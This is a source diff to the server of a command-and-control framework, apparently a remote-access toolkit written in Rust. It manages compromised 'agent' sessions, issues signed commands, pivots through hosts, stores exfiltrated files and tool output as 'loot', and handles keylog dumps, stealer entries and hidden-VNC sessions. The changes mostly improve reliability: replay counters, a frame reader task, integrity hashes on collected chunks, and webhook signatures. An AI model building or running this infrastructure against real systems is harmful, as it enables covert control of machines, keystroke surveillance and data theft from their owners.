@@ -19,9 +19,14 @@ use crate::common::{
 use crate::config::config;
 use crate::database::{self, DbPool};
 use crate::api::SharedResults;
-use crate::rcm::{self, PackageManager, CollectedMeta, ScreenshotMeta, KeyCapture, KeyEvent};
+use crate::rcm::{self, PackageManager, CollectedMeta, ScreenshotMeta, KeyCapture, KeyEvent, StealerEntry};
 use std::sync::Arc;
 use crate::transport::{BoxedStream, C2Stream};
+
+// HVNC server-side registry + wire interception (src/server/hvnc.rs),
+// declared via #[path] (win_resolve precedent) to keep mod trees stable.
+#[path = "hvnc.rs"]
+pub mod hvnc;
 
 /// Build the SPEC §5.3 os-version fingerprint entry shared by
 /// seed_rcm_fingerprint (at registration) and package_for_session (on the
@@ -100,13 +105,24 @@ fn rcm_entry_ts(v: &serde_json::Value) -> Option<DateTime<Utc>> {
     }
 }
 
+/// Decide the stored screenshot extension: a known announced
+/// image format wins verbatim; anything else falls back to the configured
+/// default (rcm.screenshot_default_ext). Pure so the decision is testable
+/// without a session.
+pub fn resolve_screenshot_ext(announced_kind: &str, configured_default: &str) -> String {
+    match announced_kind {
+        "png" | "jpg" | "bmp" => announced_kind.to_string(),
+        _ => configured_default.to_string(),
+    }
+}
+
 /// Build a ScreenshotMeta with only the fields we actually know populated;
 /// every other optional key is None (rendered as NONE in the sidecar).
 fn rcm_screenshot_meta(captured_at: DateTime<Utc>, toolspecific: String, monitor: Option<String>) -> ScreenshotMeta {
     ScreenshotMeta {
         captured_at,
         toolspecific,
-        ext: "png".to_string(),
+        ext: resolve_screenshot_ext("", &config().rcm.screenshot_default_ext),
         originalsize: None,
         isfullscreen: None,
         isminimized: None,
@@ -184,12 +200,131 @@ pub(crate) fn package_if_exists(hostname: &str, computer_id: &str) -> Option<Arc
     }
 }
 
+/// True when the package tree contains NOTHING but the fresh-init set:
+/// the ownership marker + fingerprint seed at the root, and (empty)
+/// standard directories - i.e. no collected artifacts, sidecars, logs or
+/// screenshots. Only pristine trees are swept for sessions that never
+/// completed registration - anything with content is kept untouched.
+fn package_dir_is_pristine(root: &std::path::Path) -> bool {
+    fn walk(dir: &std::path::Path, is_root: bool) -> bool {
+        let entries = match std::fs::read_dir(dir) {
+            Ok(e) => e,
+            Err(_) => return false,
+        };
+        for entry in entries.flatten() {
+            let name = entry.file_name();
+            let path = entry.path();
+            // Fresh-package metadata created by init_new_package.
+            if is_root && (name == ".rcmtarget" || name == "fingerprint.RCM.xml") {
+                // ...but never through a symlink.
+                if path.symlink_metadata().map(|m| m.file_type().is_symlink()).unwrap_or(true) {
+                    return false;
+                }
+                continue;
+            }
+            // Never follow symlinks: foreign content vetoes the sweep.
+            let md = match path.symlink_metadata() {
+                Ok(m) => m,
+                Err(_) => return false,
+            };
+            if md.file_type().is_symlink() || !md.is_dir() {
+                return false;
+            }
+            if !walk(&path, false) {
+                return false;
+            }
+        }
+        true
+    }
+    walk(root, true)
+}
+
+/// Failed-registration cleanup: when a connection never completes
+/// registration (unknown build id, challenge/HMAC failure, DB error), any
+/// package dir attributed to the announced identity must not linger as
+/// empty loot clutter. Removes the tree ONLY when it is still pristine
+/// (marker + empty standard dirs, no artifacts) and evicts the target from
+/// the registry cache so a later legitimate artifact recreates it cleanly.
+/// Never panics; removal failures are logged, not fatal.
+pub(crate) fn sweep_unregistered_package(hostname: &str, computer_id: &str) {
+    let Some(pkg) = package_if_exists(hostname, computer_id) else { return; };
+    let root = pkg.root().to_path_buf();
+    if !package_dir_is_pristine(&root) {
+        return;
+    }
+    // Evict BEFORE deleting so no cached manager observes a missing root.
+    rcm::registry().evict_target(hostname, computer_id, &pkg.root_name());
+    if let Err(e) = std::fs::remove_dir_all(&root) {
+        warn!("failed-registration sweep could not remove {}: {}", root.display(), e);
+    } else {
+        info!("failed-registration sweep removed pristine package dir {}", root.display());
+    }
+}
+
+/// RAII guard armed with the announced (hostname, computer_id) right after
+/// the ClientHello parses. If the scope exits before disarm() (i.e. the
+/// session never completed registration), the pristine-package sweep runs.
+/// Registration itself is lazy about package creation, so this is the
+/// defense-in-depth net for the "folders in loot, session never registered"
+/// failure mode.
+pub(crate) struct RegistrationGuard {
+    identity: Option<(String, String)>,
+}
+
+impl RegistrationGuard {
+    pub(crate) fn pending() -> Self {
+        RegistrationGuard { identity: None }
+    }
+
+    pub(crate) fn track(&mut self, hostname: &str, computer_id: &str) {
+        self.identity = Some((hostname.to_string(), computer_id.to_string()));
+    }
+
+    /// Registration completed - the package (when lazily created) belongs
+    /// to a legitimate session and must be left alone.
+    pub(crate) fn disarm(mut self) {
+        self.identity = None;
+    }
+}
+
+impl Drop for RegistrationGuard {
+    fn drop(&mut self) {
+        if let Some((hostname, computer_id)) = self.identity.take() {
+            sweep_unregistered_package(&hostname, &computer_id);
+        }
+    }
+}
+
 /// Seed the RCM package fingerprint for a freshly registered target
 /// (SPEC §5.3). uid is ABSENT - insufficient data for the REQ-7.2 hash,
 /// which Table 1 permits during collection. Non-fatal: errors are logged.
 ///
 /// Lazy packages: the fingerprint is only enriched when a package ALREADY
 /// exists on disk; registration itself must never create one.
+/// SOW-2.15: open the target evidence trail at first contact. Creates
+/// the RCM package eagerly (fingerprint entry + custody REGISTER event +
+/// package log) so a session that never produces a collected artifact
+/// still leaves a fingerprint/custody record from check-in. Non-fatal.
+pub(crate) fn ensure_rcm_package(hostname: &str, computer_id: &str, os: &str) {
+    let (hostname, computer_id, os) =
+        (hostname.to_string(), computer_id.to_string(), os.to_string());
+    tokio::task::spawn_blocking(move || {
+        match rcm::registry().for_target(&hostname, &computer_id) {
+            Ok(pkg) => {
+                upsert_fingerprint_entry(&pkg, &hostname,
+                    os_fingerprint_entry(&hostname, &os, &computer_id));
+                let _ = pkg.custody(&rcm::tool_stamp(),
+                    rcm::custody::CustodyAction::Register, None,
+                    Some(&format!("session registered (hostname={}, os={})", hostname, os)));
+                let _ = pkg.log("agent", "INFO",
+                    "session registered; evidence package opened at first contact");
+            }
+            Err(e) => warn!("RCM package ensure failed for {}: {}", hostname, e),
+        }
+    });
+}
+
+#[allow(dead_code)]
 pub(crate) fn seed_rcm_fingerprint(hostname: &str, computer_id: &str, os: &str) {
     let (hostname, computer_id, os) =
         (hostname.to_string(), computer_id.to_string(), os.to_string());
@@ -321,7 +456,26 @@ pub(crate) fn notify_new_session_webhook(
         };
 
         let payload = new_session_webhook_payload(sess_id, &hostname, &ip, &os);
-        let _ = client.post(&webhook_url).json(&payload).send().await;
+        // Sign the exact body bytes so receivers can authenticate the C2:
+        // X-RCM-Signature = hex(HMAC-SHA256(webhook_secret, body)).
+        let body = match serde_json::to_vec(&payload) {
+            Ok(b) => b,
+            Err(_) => return,
+        };
+        let mut req = client.post(&webhook_url)
+            .header(reqwest::header::CONTENT_TYPE, "application/json");
+        if let Some(secret_b64) = database::get_or_create_webhook_secret(&conn) {
+            use base64::Engine as _;
+            if let Ok(secret) = base64::engine::general_purpose::URL_SAFE_NO_PAD.decode(secret_b64.as_bytes()) {
+                use hmac::{Hmac, Mac};
+                use sha2::Sha256;
+                let mut mac = Hmac::<Sha256>::new_from_slice(&secret).expect("HMAC accepts any key length");
+                mac.update(&body);
+                let sig: String = mac.finalize().into_bytes().iter().map(|b| format!("{:02x}", b)).collect();
+                req = req.header("X-RCM-Signature", sig);
+            }
+        }
+        let _ = req.body(body).send().await;
     });
 }
 
@@ -557,6 +711,7 @@ async fn run_hibernation_tasks(
     writer: &mut tokio::io::WriteHalf<C2Stream>,
     active_profile: &MalleableProfile,
     results: &SharedResults,
+    sessions: &SharedSessions,
 ) {
     let tasks = match db.get() {
         Ok(conn) => {
@@ -571,8 +726,10 @@ async fn run_hibernation_tasks(
     while let Some(task) = task_iter.next() {
         let request_id = *counter;
         *counter += 1;
+        // Bind the real session id - it is part of the signed blob, so
+        // stamping a constant here weakened the session-binding property.
         let mut secured = SecuredCommand {
-            session_id: "sess".to_string(), counter: request_id,
+            session_id: sess_id.to_string(), counter: request_id,
             nonce: rand::random(), timestamp: Utc::now(),
             command: task.command.clone(), signature: String::new(),
         };
@@ -605,7 +762,7 @@ async fn run_hibernation_tasks(
 
         match delivery {
             Ok(response) if response.request_id == request_id => {
-                process_response(sess_id, response.clone(), results, db).await;
+                process_response(sess_id, response.clone(), results, db, sessions).await;
                 if let Ok(conn) = db.get() {
                     if response.exit_code == 0 && response.error.is_empty() {
                         database::complete_task(&conn, &task.task_id, &response.output);
@@ -677,6 +834,13 @@ pub fn handle_connection(
             Ok(h) => h,
             Err(e) => { error!("JSON Error from {}: {}", addr, e); return; }
         };
+
+        // Failed-registration sweep: if this connection returns before the
+        // session row exists (unknown build id, challenge failure, DB
+        // error), remove any PRISTINE package dir attributed to the
+        // announced identity so rejected sessions leave no loot folders.
+        let mut reg_guard = RegistrationGuard::pending();
+        reg_guard.track(&hello.hostname, &hello.computer_id);
 
         // 2. Authentication & Profile Loading
         let (signing_key, active_profile, profile_name, challenge_key_opt) = {
@@ -824,14 +988,21 @@ pub fn handle_connection(
                 },
             }
         };
-        if hello.hibernation_mode {
-            if let Ok(conn) = db.get() {
-                database::set_session_active(&conn, sess_id, true);
-            }
+        // Mark the session active in the DB for EVERY connected session,
+        // not just hibernation ones: the hosts API surfaces this flag as
+        // is_active and the disconnect path clears it, so gating the set
+        // on hibernation_mode left all normal live sessions reporting
+        // inactive in the panel.
+        if let Ok(conn) = db.get() {
+            database::set_session_active(&conn, sess_id, true);
         }
 
+        // Registration committed: the package (lazily created on the first
+        // artifact) now belongs to a legitimate session - disarm the sweep.
+        reg_guard.disarm();
+
         // Seed the RCM fingerprint for this target (SPEC §5.3) - non-fatal.
-        seed_rcm_fingerprint(&hello.hostname, &hello.computer_id, &hello.os);
+        ensure_rcm_package(&hello.hostname, &hello.computer_id, &hello.os);
         
         let conn_type = if let Some(pid) = parent_id { format!("Tunneled via #{}", pid) } else { "Direct".to_string() };
         
@@ -858,26 +1029,33 @@ pub fn handle_connection(
         
         let tx_recon = tx.clone(); // Clone before move into Session
         
-        let mut counter = if hello.hibernation_mode {
-            db.get()
-                .map(|conn| database::max_command_request_id(&conn, sess_id).saturating_add(1))
-                .unwrap_or(1)
-        } else {
-            1
-        };
+        // Counter continuity per agent: the replay guard on the agent is
+        // process-lifetime, so a new session (reconnect, C2 fallback,
+        // server restart) must resume above every counter this computer
+        // has already been sent, not restart at 1 - otherwise every
+        // command is dropped as a replay and the agent stays connected
+        // but uncommandable forever.
+        let mut counter = db.get()
+            .map(|conn| database::max_command_request_id_for_computer(&conn, &hello.computer_id).saturating_add(1))
+            .unwrap_or(1);
+        let dep_report = hello.dep_report.clone().unwrap_or_default();
         sessions.insert(sess_id, Session {
             id: sess_id, transport: SessionTransport::Tls,
-            computer_id: hello.computer_id, addr, hostname: hello.hostname,
-            os: hello.os, tx, signing_key: signing_key.clone(), parent_id,
+            computer_id: hello.computer_id.clone(), addr, hostname: hello.hostname.clone(),
+            os: hello.os.clone(), tx, signing_key: signing_key.clone(), parent_id,
             last_seen: last_seen.clone(),
             interfaces: hello.interfaces.clone(),
             hibernation_mode: hello.hibernation_mode,
+            dep_abi: dep_report.dep_abi.clone(),
+            platform: dep_report.platform.clone(),
+            capabilities: dep_report.capabilities.clone(),
+            cached_deps: dep_report.cached_deps.clone(),
         });
 
         if hello.hibernation_mode {
             run_hibernation_tasks(
                 sess_id, &db, hello.task_batch_size, &signing_key, &mut counter,
-                &mut reader, &mut writer, &active_profile, &results,
+                &mut reader, &mut writer, &active_profile, &results, &sessions,
             ).await;
             if let Ok(conn) = db.get() { database::set_session_active(&conn, sess_id, false); }
             // Keep the offline session visible and its command channel open;
@@ -889,13 +1067,33 @@ pub fn handle_connection(
         // 3b. Auto-recon: fire saved commands on new session
         spawn_auto_recon(sess_id, db.clone(), tx_recon);
 
+        // 3c. Depot preload: push RCM_DEP_PRELOAD deps the agent lacks.
+        crate::server::deps::spawn_preload(sess_id, sessions.clone(), db.clone());
+
         // 4. Main Loop
+        // Frame reads run in a dedicated task that owns the read half and
+        // forwards only COMPLETE frames over the channel. Reading inline
+        // inside select! was the root cause of the HVNC-click desync: when
+        // the send branch won while a recv future had already pulled part
+        // of the next frame off the TLS stream, the future was dropped and
+        // those bytes were lost, so the next read parsed response-payload
+        // bytes as a u32 length ("Frame too large") and killed the session.
+        let (frame_tx, mut frame_rx) = mpsc::channel::<Result<Vec<u8>, std::io::Error>>(64);
+        let active_profile_rd = active_profile.clone();
+        let mut reader_task = tokio::spawn(async move {
+            loop {
+                match DataMolder::recv(&mut reader, &active_profile_rd).await {
+                    Ok(b) => { if frame_tx.send(Ok(b)).await.is_err() { break; } }
+                    Err(e) => { let _ = frame_tx.send(Err(e)).await; break; }
+                }
+            }
+        });
         loop {
             tokio::select! {
                 // A. Send Command
                 Some((cmd_txt, callback)) = rx.recv() => {
                     let mut cmd = SecuredCommand {
-                        session_id: "sess".to_string(), counter, nonce: rand::random(),
+                        session_id: sess_id.to_string(), counter, nonce: rand::random(),
                         timestamp: Utc::now(), command: cmd_txt.clone(), signature: String::new()
                     };
                     
@@ -921,18 +1119,28 @@ pub fn handle_connection(
                         }
                     };
                     
-                    if DataMolder::send(&mut writer, &j, &active_profile).await.is_err() { break; }
-                    
+                    match DataMolder::send(&mut writer, &j, &active_profile).await {
+                        Ok(()) => {}
+                        Err(e) => { error!(session_id = sess_id, error = %e, "session command send error"); break; }
+                    }
                     if let Some(cb) = callback { let _ = cb.send(counter); }
                     counter += 1;
                 }
 
-                // B. Receive Data
-                res = DataMolder::recv(&mut reader, &active_profile) => {
+                // B. Receive Data (whole frames only - the reader task can
+                // never be interrupted mid-frame)
+                Some(res) = frame_rx.recv() => {
                     match res {
+                        Err(e) => { error!(session_id = sess_id, error = %e, "session recv error"); reader_task.abort(); break; }
                         Ok(b) => {
                             // Update heartbeat timestamp
                             last_seen.store(chrono::Utc::now().timestamp(), std::sync::atomic::Ordering::Relaxed);
+                            // Application heartbeat frame from the agent:
+                            // consumed here (already counted in last_seen),
+                            // never parsed as pivot/command/output.
+                            if b.as_slice() == br#"{\"rcm_hb\":1}"# {
+                                continue;
+                            }
                             if let Ok(frame) = serde_json::from_slice::<PivotFrame>(&b) {
                                 let child_id = frame.source;
                                 if let Some(stop_id) = parse_pivot_close_frame(&frame) {
@@ -1020,10 +1228,15 @@ pub fn handle_connection(
                                 continue;
                             }
                             if let Ok(r) = serde_json::from_slice::<CommandResponse>(&b) {
-                                process_response(sess_id, r, &results, &db).await;
+                                process_response(sess_id, r, &results, &db, &sessions).await;
+                            } else if let Ok(ev) = serde_json::from_slice::<crate::common::DepEvent>(&b) {
+                                // F1 dep ledger events are standalone named
+                                // JSON objects on the outbound channel.
+                                if ev.r#type == "dep_event" {
+                                    crate::server::deps::process_dep_event(&db, &sessions, sess_id, &ev);
+                                }
                             }
                         }
-                        Err(_) => break,
                     }
                 }
                 
@@ -1037,7 +1250,10 @@ pub fn handle_connection(
                     }
                     let frame = PivotFrame { stream_id: 0, destination: target, source: 0, data, metadata: String::new() };
                     if let Ok(j) = serde_json::to_vec(&frame) {
-                        if DataMolder::send(&mut writer, &j, &active_profile).await.is_err() { break; }
+                        match DataMolder::send(&mut writer, &j, &active_profile).await {
+                        Ok(()) => {}
+                        Err(e) => { error!(session_id = sess_id, error = %e, "session command send error"); break; }
+                    }
                     }
                 }
 
@@ -1058,10 +1274,20 @@ pub fn handle_connection(
                 }
             }
         }
+        reader_task.abort();
         for (_, virtual_session) in virtual_sessions.drain() {
             virtual_session.bridge_task.abort();
         }
         sessions.remove(&sess_id);
+        // Clear the DB is_active flag on the normal disconnect path. Only
+        // the hibernation branch and the beacon-mode API toggle used to do
+        // this, so every session that dropped silently (ghost half-open
+        // sockets, network blips) stayed is_active=1 in the panel forever.
+        if let Ok(conn) = db.get() { database::set_session_active(&conn, sess_id, false); }
+        crate::server::deps::session_keyring().drop(sess_id);
+        // Interactive-access cleanup: drop the session's PTY/stream hub
+        // entries so live viewers observe closed channels.
+        crate::server::interactive::lock_hub().drop_session(sess_id);
         info!(session_id = sess_id, "Session Disconnected");
         println!("\n[-] Session {} disconnected.", sess_id);
     })
@@ -1071,12 +1297,13 @@ pub fn handle_connection(
 /// one of these is a protocol message; anything else in a multi-line
 /// response is plain command output that must fall through to the normal
 /// output path (results map + DB + println) rather than vanish.
-const WIRE_PREFIXES: [&str; 5] = [
+const WIRE_PREFIXES: [&str; 6] = [
     "file:meta|",
     "file:data_batch|",
     "file:data|",
     "file:chunk|",
     "file:report_batch|",
+    "out:chunk|",
 ];
 
 /// Partition a multi-line response into known `file:` wire messages and
@@ -1117,8 +1344,82 @@ fn handle_file_line(
     line: &str,
     pkg: Option<&Arc<PackageManager>>,
     transfer_id: &str,
-) {
+) -> Option<String> {
+    // Returns Some(target_path) when a file was actually stored (the loot
+    // alert hook matches on it); None for meta/report/failed lines.
     use rcm::custody::CustodyAction;
+
+    // out:chunk|<root>|<rel>|<idx>|<total>|<b64>[|<chunk_sha>[|<whole_sha>]]
+    // Tool-output artifact store: lands under output/<tool>/... in the RCM
+    // package tree (what the panel loot browser renders under loot), NOT
+    // downloads/. root/rel are validated server-side (output/-rooted, no
+    // traversal) before anything touches disk. No loot-alert matching:
+    // these are agent-produced tool artifacts, not downloaded files.
+    if let Some(rest) = line.strip_prefix("out:chunk|") {
+        let parts: Vec<&str> = rest.splitn(7, '|').collect();
+        if parts.len() < 5 {
+            log_wire_malformed(sess_id, pkg,
+                &format!("malformed out:chunk line ({} of >=5 fields after prefix)", parts.len()));
+            return None;
+        }
+        let (root, rel) = (parts[0], parts[1]);
+        let chunk_idx    = parts[2].parse::<u64>().unwrap_or(0);
+        let total_chunks = parts[3].parse::<u64>().unwrap_or(1);
+        let Some(pkg) = pkg else {
+            error!(sess_id, file = rel, "No RCM package for session; dropping out:chunk");
+            return None;
+        };
+        let max_b64 = config().transfer.max_chunk_b64_bytes;
+        if parts[4].len() > max_b64 {
+            error!(sess_id, root, file = rel, chunk = chunk_idx,
+                b64_len = parts[4].len(), cap = max_b64,
+                "out:chunk b64 payload exceeds cap; dropping");
+            let _ = pkg.log("agent", "ERROR",
+                &format!("FAILED out:chunk {}/{} for {}/{}: b64 payload {} bytes exceeds cap {}",
+                    chunk_idx, total_chunks, root, rel, parts[4].len(), max_b64));
+            return None;
+        }
+        match BASE64.decode(parts[4]) {
+            Ok(bytes) => {
+                if let Some(announced_chunk) = parts.get(5) {
+                    use sha2::Digest as _;
+                    let actual = sha2::Sha256::digest(&bytes);
+                    let actual_hex = format!("{:x}", actual);
+                    if !actual_hex.eq_ignore_ascii_case(announced_chunk.trim()) {
+                        error!(sess_id, root, file = rel, chunk = chunk_idx,
+                            announced = %announced_chunk, actual = %actual_hex,
+                            "out:chunk sha256 mismatch; dropping");
+                        let _ = pkg.log("agent", "ERROR",
+                            &format!("FAILED out:chunk {}/{} for {}/{}: sha256 mismatch",
+                                chunk_idx, total_chunks, root, rel));
+                        return None;
+                    }
+                }
+                let whole = if chunk_idx + 1 >= total_chunks { parts.get(6).map(|s| s.trim()) } else { None };
+                match pkg.store_output_chunk(root, rel, chunk_idx, total_chunks, &bytes, transfer_id, whole) {
+                    Ok(true) => {
+                        info!(sess_id, root, file = rel, chunks = total_chunks, "Tool output stored");
+                        let _ = pkg.custody(&rcm::tool_stamp(), CustodyAction::Collect,
+                            None, Some(&format!("Output stored {}/{} ({} chunks)", root, rel, total_chunks)));
+                        let _ = pkg.log("agent", "INFO",
+                            &format!("Output stored: {}/{} ({} chunks)", root, rel, total_chunks));
+                    }
+                    Ok(false) => { /* mid-transfer; .part kept for resumption */ }
+                    Err(e) => {
+                        error!(sess_id, root, file = rel, chunk = chunk_idx, error = %e, "out:chunk save failed");
+                        let _ = pkg.log("agent", "ERROR",
+                            &format!("FAILED out:chunk {}/{} for {}/{}: {}", chunk_idx, total_chunks, root, rel, e));
+                    }
+                }
+            }
+            Err(e) => {
+                error!(sess_id, root, file = rel, chunk = chunk_idx, error = %e, "out:chunk b64 decode failed");
+                let _ = pkg.log("agent", "ERROR",
+                    &format!("FAILED out:chunk {}/{} for {}/{}: b64 decode: {}", chunk_idx, total_chunks, root, rel, e));
+            }
+        }
+        return None;
+    }
 
     // file:meta|<batch_ts>|<rel>|<abs>|<json_b64> - optional metadata
     // announcement sent BEFORE the file data it describes.
@@ -1127,7 +1428,7 @@ fn handle_file_line(
         if parts.len() != 4 {
             log_wire_malformed(sess_id, pkg,
                 &format!("malformed file:meta line ({} of 4 fields after prefix)", parts.len()));
-            return;
+            return None;
         }
         let (batch_ts, rel, abs, json_b64) = (parts[0], parts[1], parts[2], parts[3]);
         let parsed = BASE64.decode(json_b64).ok()
@@ -1154,7 +1455,7 @@ fn handle_file_line(
                 warn!(sess_id, "No RCM package for session; dropping file:meta");
             }
         }
-        return;
+        return None;
     }
 
     // file:data_batch|<batch>|<root>|<rel>|<perms>|<b64> - legacy batch
@@ -1164,22 +1465,23 @@ fn handle_file_line(
         if parts.len() != 6 {
             log_wire_malformed(sess_id, pkg,
                 &format!("malformed file:data_batch line ({} of 6 fields)", parts.len()));
-            return;
+            return None;
         }
         let (batch, root, rel, b64) = (parts[1], parts[2], parts[3], parts[5]);
         let Some(pkg) = pkg else {
             error!(sess_id, file = rel, "No RCM package for session; dropping file:data_batch");
-            return;
+            return None;
         };
         let (abs, meta) = pkg.take_file_meta(batch, rel)
             .unwrap_or_else(|| (rel.to_string(), CollectedMeta::default()));
         match BASE64.decode(b64) {
             Ok(bytes) => match pkg.store_collected(&abs, &bytes, &meta) {
                 Ok(stored) => {
-                    let _ = pkg.custody("rcm-server", CustodyAction::Collect,
+                    let _ = pkg.custody(&rcm::tool_stamp(), CustodyAction::Collect,
                         None, Some(&format!("Collected {}", abs)));
                     let _ = pkg.log("agent", "INFO",
                         &format!("Downloaded: {} (batch {} root {}) -> {}", rel, batch, root, stored));
+                    return Some(abs);
                 }
                 Err(e) => {
                     let _ = pkg.log("agent", "ERROR", &format!("FAILED: {} - {}", rel, e));
@@ -1189,7 +1491,7 @@ fn handle_file_line(
                 let _ = pkg.log("agent", "ERROR", &format!("FAILED: {} - b64 decode: {}", rel, e));
             }
         }
-        return;
+        return None;
     }
 
     // file:data|<path>|<perms>|<b64> - single-file download.
@@ -1198,19 +1500,19 @@ fn handle_file_line(
         if parts.len() != 4 {
             log_wire_malformed(sess_id, pkg,
                 &format!("malformed file:data line ({} of 4 fields)", parts.len()));
-            return;
+            return None;
         }
         let (path, b64) = (parts[1], parts[3]);
         let Some(pkg) = pkg else {
             error!(sess_id, file = path, "No RCM package for session; dropping file:data");
-            return;
+            return None;
         };
         let (abs, meta) = pkg.take_file_meta("-", path)
             .unwrap_or_else(|| (path.to_string(), CollectedMeta::default()));
         match BASE64.decode(b64) {
             Ok(bytes) => match pkg.store_collected(&abs, &bytes, &meta) {
                 Ok(stored) => {
-                    let _ = pkg.custody("rcm-server", CustodyAction::Collect,
+                    let _ = pkg.custody(&rcm::tool_stamp(), CustodyAction::Collect,
                         None, Some(&format!("Collected {}", abs)));
                     let _ = pkg.log("agent", "INFO",
                         &format!("collected {} -> {}", abs, stored));
@@ -1218,6 +1520,7 @@ fn handle_file_line(
                     // `stored` is already package-relative
                     // ("downloads/C/..."); prefix the root name once.
                     println!("\n[+] Single Download: {}/{}", pkg.root_name(), stored);
+                    return Some(abs);
                 }
                 Err(e) => {
                     let _ = pkg.log("agent", "ERROR",
@@ -1233,17 +1536,19 @@ fn handle_file_line(
                 println!("\n[-] Save Error: {}", e);
             }
         }
-        return;
+        return None;
     }
 
-    // file:chunk|<batch_ts>|<root>|<rel>|<idx>|<total>|<b64> - one piece of
-    // a chunked large-file transfer (7 fields, 6 pipes -> splitn(7)).
+    // file:chunk|<batch_ts>|<root>|<rel>|<idx>|<total>|<b64>[|<chunk_sha256>[|<whole_sha256>]]
+    // v1 agents send 7 fields; v2 agents append the chunk digest (field 8)
+    // and, on the final chunk, the whole-file digest (field 9). splitn(10)
+    // keeps b64 free of the digest tail for both vintages.
     if line.starts_with("file:chunk|") {
-        let parts: Vec<&str> = line.splitn(7, '|').collect();
-        if parts.len() != 7 {
+        let parts: Vec<&str> = line.splitn(10, '|').collect();
+        if parts.len() < 7 {
             log_wire_malformed(sess_id, pkg,
-                &format!("malformed file:chunk line ({} of 7 fields)", parts.len()));
-            return;
+                &format!("malformed file:chunk line ({} of >=7 fields)", parts.len()));
+            return None;
         }
         let (batch_ts, root, rel) = (parts[1], parts[2], parts[3]);
         // Parse as u64 - agent uses u64 to handle files >4 GB on 32-bit targets.
@@ -1251,7 +1556,7 @@ fn handle_file_line(
         let total_chunks = parts[5].parse::<u64>().unwrap_or(1);
         let Some(pkg) = pkg else {
             error!(sess_id, file = rel, "No RCM package for session; dropping file:chunk");
-            return;
+            return None;
         };
         // NOTE: for old agents the rel path of single-file chunked
         // downloads is the absolute path with '/' separators -
@@ -1261,16 +1566,49 @@ fn handle_file_line(
         // evicted only after the transfer finalizes (Ok(true)).
         let (abs, meta) = pkg.peek_file_meta(batch_ts, rel)
             .unwrap_or_else(|| (rel.to_string(), CollectedMeta::default()));
+        // Per-chunk integrity: v2 agents append the chunk digest (field 8)
+        // and the sender's whole-file digest on the final chunk (field 9).
+        // A mismatch is dropped on the floor and logged - never assembled.
+        //
+        // Payload cap first (transfer.max_chunk_b64_bytes): an oversized
+        // base64 chunk is rejected before any decode/allocation.
+        let max_b64 = config().transfer.max_chunk_b64_bytes;
+        if parts[6].len() > max_b64 {
+            error!(sess_id, file = rel, chunk = chunk_idx,
+                b64_len = parts[6].len(), cap = max_b64,
+                "Chunk b64 payload exceeds cap; dropping");
+            let _ = pkg.log("agent", "ERROR",
+                &format!("FAILED chunk {}/{} for {}: b64 payload {} bytes exceeds cap {}",
+                    chunk_idx, total_chunks, rel, parts[6].len(), max_b64));
+            return None;
+        }
         match BASE64.decode(parts[6]) {
-            Ok(bytes) => match pkg.store_collected_chunk(&abs, chunk_idx, total_chunks, &bytes, transfer_id, &meta) {
+            Ok(bytes) => {
+                if let Some(announced_chunk) = parts.get(7) {
+                    use sha2::Digest as _;
+                    let actual = sha2::Sha256::digest(&bytes);
+                    let actual_hex = format!("{:x}", actual);
+                    if !actual_hex.eq_ignore_ascii_case(announced_chunk.trim()) {
+                        error!(sess_id, file = rel, chunk = chunk_idx,
+                            announced = %announced_chunk, actual = %actual_hex,
+                            "Chunk sha256 mismatch; dropping");
+                        let _ = pkg.log("agent", "ERROR",
+                            &format!("FAILED chunk {}/{} for {}: sha256 mismatch (announced {}, actual {})",
+                                chunk_idx, total_chunks, rel, announced_chunk.trim(), actual_hex));
+                        return None;
+                    }
+                }
+                let whole = if chunk_idx + 1 >= total_chunks { parts.get(8).map(|s| s.trim()) } else { None };
+                match pkg.store_collected_chunk(&abs, chunk_idx, total_chunks, &bytes, transfer_id, &meta, whole) {
                 Ok(true) => {
                     // Finalized: evict the meta-cache entry now.
                     let _ = pkg.take_file_meta(batch_ts, rel);
                     info!(sess_id, file = rel, chunks = total_chunks, "Chunked download complete");
-                    let _ = pkg.custody("rcm-server", CustodyAction::Collect,
+                    let _ = pkg.custody(&rcm::tool_stamp(), CustodyAction::Collect,
                         None, Some(&format!("Collected {}", abs)));
                     let _ = pkg.log("agent", "INFO",
                         &format!("Downloaded: {} ({} chunks) [batch {} root {}]", rel, total_chunks, batch_ts, root));
+                    return Some(abs);
                 }
                 Ok(false) => { /* mid-transfer; .part kept for resumption */ }
                 Err(e) => {
@@ -1278,14 +1616,15 @@ fn handle_file_line(
                     let _ = pkg.log("agent", "ERROR",
                         &format!("FAILED chunk {}/{} for {}: {}", chunk_idx, total_chunks, rel, e));
                 }
-            },
+                }
+            }
             Err(e) => {
                 error!(sess_id, file = rel, chunk = chunk_idx, error = %e, "Chunk b64 decode failed");
                 let _ = pkg.log("agent", "ERROR",
                     &format!("FAILED chunk {}/{} for {}: b64 decode: {}", chunk_idx, total_chunks, rel, e));
             }
         }
-        return;
+        return None;
     }
 
     // file:report_batch|<batch>|<root>|<json> - batch summary. Recorded in
@@ -1295,12 +1634,12 @@ fn handle_file_line(
         if parts.len() != 4 {
             log_wire_malformed(sess_id, pkg,
                 &format!("malformed file:report_batch line ({} of 4 fields)", parts.len()));
-            return;
+            return None;
         }
         let (batch, root, json) = (parts[1], parts[2], parts[3]);
         let Some(pkg) = pkg else {
             error!(sess_id, batch = root, "No RCM package for session; dropping file:report_batch");
-            return;
+            return None;
         };
         let _ = pkg.log("agent", "INFO", &format!("batch report {}: {}", root, json));
         // One-line custody summary parsed from the report counts.
@@ -1314,18 +1653,19 @@ fn handle_file_line(
                 format!("batch {}: {} found, {} collected, {} failed", batch, found, ok, failed)
             })
             .unwrap_or_else(|_| format!("batch {} report received", batch));
-        let _ = pkg.custody("rcm-server", CustodyAction::Collect, None, Some(&summary));
+        let _ = pkg.custody(&rcm::tool_stamp(), CustodyAction::Collect, None, Some(&summary));
         info!(sess_id, batch = root, "Batch Download Complete");
         println!("\n[+] Batch Complete: {} — {}", root, summary);
-        return;
+        return None;
     }
+    None
 }
 
 /// Extract the payload of a `<MARKER>:` dump (e.g. KEYLOG_DUMP) from command
 /// output. Returns Some(payload) ONLY when the output actually IS a dump:
-///   - output starts with "<MARKER>:"                       -> rest is payload
-///   - output is the job wrapper "JOB_FINAL:<id>|<MARKER>:…" -> payload after
-///     the wrapper prefix, marker anchored at the remainder start
+/// - output starts with "<MARKER>:" -> rest is payload
+/// - output is the job wrapper "JOB_FINAL:<id>|<MARKER>:…" -> payload after
+/// the wrapper prefix, marker anchored at the remainder start
 /// Any other output that merely CONTAINS the marker substring (ordinary
 /// shell output mentioning it, or a crafted suffix) returns None so it
 /// falls through to the normal output path UNTOUCHED.
